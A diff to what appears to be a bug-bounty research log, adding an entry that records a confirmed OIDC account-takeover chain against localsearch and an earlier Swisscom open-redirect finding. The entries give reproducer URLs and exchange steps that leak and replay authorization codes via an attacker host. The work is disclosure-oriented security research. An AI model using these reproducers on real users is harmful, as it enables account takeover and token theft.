@@ -107,3 +107,12 @@
 - **Reproducer:** `https://identity.prod.mdl.swisscom.ch/login?client_id=mycloud&response_type=code&scope=openid&state=qzR&redirect_uri=https%3A%2F%2Fidentity.prod.mdl.swisscom.ch%2Foidc%2Flogin%3Fredirect_uri%3Dhttps%3A%2F%2Fmadd.click%2Fqz` (login, record the chain)
 - **Evidence:** `/oidc/login` → 302 `/oauth2/authorization/swisscom-login` + `Set-Cookie REDIRECT_URI=<b64 full URL>`; `/init-login` same allow-list
 - **Next step:** one logged-in run (RUN2_RESULTS.md §2)
+
+## [2026-12-28 12:15] localsearch OIDC v2 — chain CONFIRMED end to end on own account (one-link business ATO)
+- **Phase:** 3 + 5b (redirect_url suffix match + open redirector on cap → code theft; exchange without client auth/PKCE/state; code replayable)
+- **Confidence:** confirmed (victim side in own browser, attacker side from a cookie-less cloud container)
+- **Chain potential:** complete — 24 h bearer for the victim's account, 13 backend audiences; same code exchanged twice
+- **Why it matters:** first-party link, genuine login page, zero further interaction for logged-in victims
+- **Reproducer:** `/v2/oidc/login?client_id=customer-apps&redirect_url=https://cap.app.localsearch.ch/oidc/clear-cookies?redirect=https://<attacker>/?x=1&code=first` → login → `<attacker>/?x=1&code=<C>` → `POST /v2/oidc/cookie {client_id,code,redirect_url}` → `/v2/oidc/user?client_id=customer-apps`
+- **Evidence:** on the researcher's machine: `handoff_2026-12-25_auth/REPORT_LOCALSEARCH_FINAL.md`, `EVIDENCE_LOCALSEARCH_2026-12-28.md`, `cdp/ls_poc_1.log` (no tokens in this repo)
+- **Next step:** researcher review, then submit as Critical to the Swisscom BBP
